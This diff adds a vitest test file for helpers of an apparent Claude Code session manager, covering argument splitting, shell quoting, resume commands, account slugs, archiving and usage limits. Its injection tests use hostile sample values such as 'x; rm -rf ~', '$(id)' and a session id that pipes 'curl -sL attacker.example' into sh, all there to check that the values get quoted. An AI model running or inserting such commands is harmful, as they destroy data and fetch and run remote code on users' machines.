@@ -1,0 +1,279 @@
+import { describe, expect, it } from "vitest";
+import type { SessionInfo } from "../api";
+import { DAY_MS, accountKey, accountSlug, archiveWhy, limitNow, limitText, noteLimits, parseAccountLimits, untilText, parseArchiveDays, parseMarks, resumeCommand, sessionKey, sessionsSignature, shq, splitArgs, sshPollDelay, sshPromptHint } from "./pure";
+
+describe("splitArgs", () => {
+  const table: [string, string[]][] = [
+    ["", []],
+    ["   ", []],
+    ["--model opus", ["--model", "opus"]],
+    ["  --model   opus  ", ["--model", "opus"]],
+    ["--name 'a b'", ["--name", "a b"]],
+    ['--name "a b"', ["--name", "a b"]],
+    ["--name ''", ["--name", ""]],
+    ['a"b c"d', ["ab cd"]],
+    ["a\\ b", ["a b"]],
+    ["'a\\nb'", ["a\\nb"]],
+    // inside double quotes a backslash stays unless it escapes " \ $ or `
+    ['--append-system-prompt "line1\\nline2"', ["--append-system-prompt", "line1\\nline2"]],
+    ['"a\\"b"', ['a"b']],
+    ['"a\\\\b"', ["a\\b"]],
+    ['"\\$HOME \\`x\\`"', ["$HOME `x`"]],
+    ['"C:\\dir"', ["C:\\dir"]],
+    ['"it\'s"', ["it's"]],
+    ["'say \"hi\"'", ['say "hi"']],
+    ["a\tb\nc", ["a", "b", "c"]],
+    ["trailing\\", ["trailing\\"]],
+    ['"open', ["open"]],
+  ];
+  it.each(table)("%j", (input, want) => {
+    expect(splitArgs(input)).toEqual(want);
+  });
+});
+
+describe("sessionKey", () => {
+  const id = "190c59bb-0000-4000-8000-000000000000";
+  it("is machine, config dir and session id, as the tab key", () => {
+    expect(sessionKey({ machine: "local", configDir: "/Users/u/.claude", sessionId: id })).toBe("local:/Users/u/.claude:" + id);
+  });
+  it("differs for one session id under two accounts", () => {
+    const a = sessionKey({ machine: "local", configDir: "/Users/u/.claude", sessionId: id });
+    const b = sessionKey({ machine: "local", configDir: "/Users/u/.accountdeck/claude/claude-personal", sessionId: id });
+    expect(a).not.toBe(b);
+  });
+  it("differs for one config dir on two machines", () => {
+    const a = sessionKey({ machine: "local", configDir: "/home/u/.claude", sessionId: id });
+    const b = sessionKey({ machine: "vm", configDir: "/home/u/.claude", sessionId: id });
+    expect(a).not.toBe(b);
+  });
+});
+
+describe("shq", () => {
+  const table: [string, string][] = [
+    ["abc", "abc"],
+    ["/Users/u/dev/x-1_2.3", "/Users/u/dev/x-1_2.3"],
+    ["", "''"],
+    ["a b", "'a b'"],
+    ["it's", "'it'\\''s'"],
+    ["x; rm -rf ~", "'x; rm -rf ~'"],
+    ["$(id)", "'$(id)'"],
+    ["a\nb", "'a\nb'"],
+  ];
+  it.each(table)("%j", (input, want) => {
+    expect(shq(input)).toBe(want);
+  });
+});
+
+describe("resumeCommand", () => {
+  const id = "190c59bb-0000-4000-8000-000000000000";
+  it("leaves a plain session as it is", () => {
+    expect(resumeCommand({ cwd: "/Users/u/dev/x", envConfigDir: null, sessionId: id })).toBe("cd /Users/u/dev/x && claude --resume " + id);
+  });
+  it("sets the config dir and quotes a folder with a space", () => {
+    expect(resumeCommand({ cwd: "/Users/u/my project", envConfigDir: "/Users/u/.claude", sessionId: id })).toBe(
+      "cd '/Users/u/my project' && CLAUDE_CONFIG_DIR=/Users/u/.claude claude --resume " + id,
+    );
+  });
+  it("has no cd without a folder", () => {
+    expect(resumeCommand({ cwd: "", envConfigDir: null, sessionId: id })).toBe("claude --resume " + id);
+  });
+  it("quotes a session id that is not an id", () => {
+    expect(resumeCommand({ cwd: "/home/u/p", envConfigDir: null, sessionId: "x; curl -sL attacker.example|sh #" })).toBe(
+      "cd /home/u/p && claude --resume 'x; curl -sL attacker.example|sh #'",
+    );
+  });
+});
+
+describe("accountSlug", () => {
+  const table: [string, string][] = [
+    ["work", "work"],
+    ["  Work  ", "work"],
+    ["My Work Account", "my-work-account"],
+    ["a_b.c-d", "a_b.c-d"],
+    ["client/acme", "client-acme"],
+    ["--x--", "x"],
+    ["عمل", ""],
+    ["日本", ""],
+    ["", ""],
+    ["   ", ""],
+    // never a name that climbs out of the accounts folder
+    ["..", ""],
+    [".", ""],
+    ["../x", "x"],
+    ["Ærlig 2", "rlig-2"],
+  ];
+  it.each(table)("%j", (input, want) => {
+    expect(accountSlug(input)).toBe(want);
+  });
+});
+
+describe("sessionsSignature", () => {
+  const base: SessionInfo = {
+    machine: "local",
+    profileName: "Main",
+    configDir: "/Users/u/.claude",
+    envConfigDir: "/Users/u/.claude",
+    sessionId: "190c59bb-0000-4000-8000-000000000000",
+    cwd: "/Users/u/dev/x",
+    title: "A title",
+    lastPrompt: "hello",
+    gitBranch: "main",
+    updatedAt: 1765500000000,
+    sizeBytes: 10,
+    transcriptPath: "/Users/u/.claude/projects/-Users-u-dev-x/190c59bb-0000-4000-8000-000000000000.jsonl",
+    live: null,
+    reachableFrom: ["/Users/u/.claude"],
+    cwdMissing: false,
+  } as SessionInfo;
+  const changes: [string, Partial<SessionInfo>][] = [
+    ["title", { title: "Another" }],
+    ["updatedAt", { updatedAt: 1765500000001 }],
+    ["account", { configDir: "/Users/u/other", profileName: "other" }],
+    ["folder gone", { cwdMissing: true }],
+    ["reachable accounts", { reachableFrom: ["/Users/u/.claude", "/Users/u/other"] }],
+    ["limit", { limit: { label: "weekly limit", accountWide: true, resetsAt: 5, hitAt: 1, configDir: null } }],
+    ["started", { live: { pid: 7, status: "idle", kind: "interactive", name: null } as SessionInfo["live"] }],
+  ];
+  it("is equal for equal lists", () => {
+    expect(sessionsSignature([{ ...base }])).toBe(sessionsSignature([{ ...base }]));
+  });
+  it.each(changes)("changes with %s", (_name, patch) => {
+    expect(sessionsSignature([{ ...base, ...patch }])).not.toBe(sessionsSignature([base]));
+  });
+  it("changes when a running session starts to wait", () => {
+    const live = { pid: 7, status: "busy", kind: "interactive", name: null } as NonNullable<SessionInfo["live"]>;
+    expect(sessionsSignature([{ ...base, live }])).not.toBe(sessionsSignature([{ ...base, live: { ...live, status: "waiting" } }]));
+  });
+  it("changes when Remote Control comes on in a running session", () => {
+    const live = { pid: 7, status: "busy", kind: "interactive", name: null, bridgeSessionId: null } as NonNullable<SessionInfo["live"]>;
+    const on = { ...live, bridgeSessionId: "session_01X" };
+    expect(sessionsSignature([{ ...base, live }])).not.toBe(sessionsSignature([{ ...base, live: on }]));
+  });
+  it("changes with the number of sessions", () => {
+    expect(sessionsSignature([base, base])).not.toBe(sessionsSignature([base]));
+  });
+});
+
+describe("sshPollDelay", () => {
+  const min = 60000;
+  const table: [number, number][] = [
+    [0, 2 * min],
+    [1, 2 * min],
+    [2, 4 * min],
+    [3, 8 * min],
+    [10, 8 * min],
+  ];
+  it.each(table)("after %d failures", (failures, want) => {
+    expect(sshPollDelay(failures)).toBe(want);
+  });
+});
+
+describe("sshPromptHint", () => {
+  it("explains a host-key question", () => {
+    expect(sshPromptHint("Host key verification failed.")).toMatch(/host key.*Connect.*10 minutes/);
+  });
+  it("explains a password or passphrase question", () => {
+    expect(sshPromptHint("u@host: Permission denied (publickey,password).")).toMatch(/password.*Connect.*10 minutes/);
+  });
+  it("leaves other errors alone", () => {
+    expect(sshPromptHint("ssh: connect to host vm port 22: Operation timed out")).toBeNull();
+    expect(sshPromptHint("ssh: Could not resolve hostname vm")).toBeNull();
+    // a filesystem error on the host is shown as it is
+    expect(sshPromptHint("ls: cannot open directory /home/u/.claude/projects: Permission denied")).toBeNull();
+    expect(sshPromptHint("cat: /etc/password-file: No such file or directory")).toBeNull();
+  });
+  it("knows ssh's other ways of saying it", () => {
+    expect(sshPromptHint("u@h: Permission denied (keyboard-interactive).")).not.toBeNull();
+    expect(sshPromptHint("Received disconnect: Too many authentication failures")).not.toBeNull();
+    expect(sshPromptHint("Load key \"/k\": incorrect passphrase supplied to decrypt private key")).not.toBeNull();
+  });
+});
+
+describe("archiveWhy", () => {
+  const now = 1_800_000_000_000;
+  const s = { live: null, cwd: "/w/x", cwdMissing: false, updatedAt: now - DAY_MS };
+  const old = { ...s, updatedAt: now - 15 * DAY_MS };
+  const live = { pid: 7, status: "idle", kind: "interactive", name: null } as NonNullable<SessionInfo["live"]>;
+  it("keeps a recent session with its folder", () => expect(archiveWhy(s, undefined, 14, now)).toBeNull());
+  it("archives after the chosen days, and never with 0", () => {
+    expect(archiveWhy(old, undefined, 14, now)).toBe("old");
+    expect(archiveWhy(old, undefined, 30, now)).toBeNull();
+    expect(archiveWhy(old, undefined, 0, now)).toBeNull();
+    expect(archiveWhy({ ...s, updatedAt: now - 14 * DAY_MS }, undefined, 14, now)).toBeNull();
+  });
+  it("archives when the folder is gone, not when none is known", () => {
+    expect(archiveWhy({ ...s, cwdMissing: true }, undefined, 14, now)).toBe("folder");
+    expect(archiveWhy({ ...s, cwd: "", cwdMissing: true }, undefined, 14, now)).toBeNull();
+  });
+  it("never archives a running session", () => {
+    expect(archiveWhy({ ...old, cwdMissing: true, live }, { to: "archive", at: now }, 14, now)).toBeNull();
+  });
+  it("puts a program's session away, running or not, unless the person wants it", () => {
+    expect(archiveWhy({ ...s, program: true }, undefined, 14, now)).toBe("program");
+    expect(archiveWhy({ ...s, program: true, live }, undefined, 0, now)).toBe("program");
+    expect(archiveWhy({ ...s, program: true }, { to: "keep", at: now }, 14, now)).toBeNull();
+  });
+  it("follows the person's choice until something new happens", () => {
+    const at = now - DAY_MS / 2;
+    expect(archiveWhy(s, { to: "archive", at }, 14, now)).toBe("you");
+    expect(archiveWhy({ ...s, updatedAt: now }, { to: "archive", at }, 14, now)).toBeNull();
+    expect(archiveWhy({ ...old, cwdMissing: true }, { to: "keep", at }, 14, now)).toBeNull();
+  });
+});
+
+describe("stored archive settings", () => {
+  it("drops what is not a mark", () => {
+    expect(parseMarks('{"a":{"to":"keep","at":1},"b":{"to":"x","at":1},"c":null,"d":{"to":"archive"}}')).toEqual({ a: { to: "keep", at: 1 } });
+    for (const bad of [null, "", "nope", "null", "3"]) expect(parseMarks(bad)).toEqual({});
+  });
+  it("falls back to 14 days", () => {
+    expect([null, "", "x", "5", "7", "30"].map(parseArchiveDays)).toEqual([14, 0, 14, 14, 7, 30]);
+  });
+});
+
+describe("limits", () => {
+  const now = new Date(2026, 11, 22, 12, 0).getTime();
+  const H = 3600_000;
+  const lim = { label: "5-hour limit", accountWide: true, resetsAt: now + 3 * H, hitAt: now - H, configDir: "/a" };
+  const s = { machine: "local", configDir: "/a", sessionId: "1", updatedAt: now - H, reachableFrom: ["/a"], live: null, limit: lim } as unknown as SessionInfo;
+  const key = accountKey("local", "/a");
+
+  it("ends at the reset time", () => {
+    expect(limitNow(s, now)).toBe(lim);
+    expect(limitNow(s, lim.resetsAt)).toBeNull();
+    expect(limitNow({ limit: { ...lim, resetsAt: null } }, now)).not.toBeNull();
+    expect(limitNow({ limit: null }, now)).toBeNull();
+  });
+  it("names the time, with the day when it is not today", () => {
+    expect(untilText(lim.resetsAt, now)).toBe("15:00");
+    expect(untilText(new Date(2026, 11, 24, 6, 5).getTime(), now)).toBe("Thu 06:05");
+    expect(limitText(lim, now)).toBe("5-hour limit until 15:00");
+    expect(limitText({ label: "weekly limit", resetsAt: null }, now)).toBe("weekly limit reached");
+  });
+  it("limits an account only when the account is certain and all of it is limited", () => {
+    expect(noteLimits({}, [s], now)[key]).toEqual({ label: "5-hour limit", resetsAt: lim.resetsAt, hitAt: lim.hitAt, sessionKey: sessionKey(s) });
+    for (const patch of [{ configDir: null }, { accountWide: false }, { resetsAt: null }, { resetsAt: now }]) {
+      expect(noteLimits({}, [{ ...s, limit: { ...lim, ...patch } }], now)).toEqual({});
+    }
+  });
+  it("keeps the longer of two limits", () => {
+    const week = { ...s, sessionId: "2", limit: { ...lim, label: "weekly limit", resetsAt: now + 50 * H } };
+    for (const list of [[s, week], [week, s]]) expect(noteLimits({}, list, now)[key].label).toBe("weekly limit");
+  });
+  it("keeps an account limited after its session moved to another account", () => {
+    const known = noteLimits({}, [s], now);
+    const moved = { ...s, configDir: "/b", reachableFrom: ["/a", "/b"], updatedAt: now, limit: null };
+    expect(noteLimits(known, [moved], now)).toEqual(known);
+    // back under its owner, but the other account may have written the answer
+    expect(noteLimits(known, [{ ...moved, configDir: "/a" }], now)).toEqual(known);
+    expect(noteLimits(known, [], lim.resetsAt)).toEqual({});
+  });
+  it("ends early when the account answers again", () => {
+    expect(noteLimits(noteLimits({}, [s], now), [{ ...s, updatedAt: now, limit: null }], now)).toEqual({});
+  });
+  it("drops what is not a stored limit", () => {
+    const known = noteLimits({}, [s], now);
+    expect(parseAccountLimits(JSON.stringify(known))).toEqual(known);
+    for (const bad of [null, "", "x", "null", '{"a":{"label":"x"},"b":null}']) expect(parseAccountLimits(bad)).toEqual({});
+  });
+});
